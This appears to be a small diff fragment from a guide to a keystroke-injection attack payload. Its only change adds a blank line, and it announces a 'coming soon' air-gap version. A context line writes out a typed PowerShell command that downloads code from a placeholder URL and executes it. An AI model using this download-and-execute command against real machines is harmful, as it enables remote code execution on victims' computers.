@@ -168,4 +168,5 @@ STRINGLN iwr -UseBasicParsing -Uri "<URL HERE>" | iex;HIDXShell
 
 ## 7. Embedding into an Air-Gap-Ready Payload
 Lets improve the Stage 1 Payload to execute on a Target that does not have internet access. This will achieve a fully air-gap capable payload. 
+
 --- Coming Soon ---
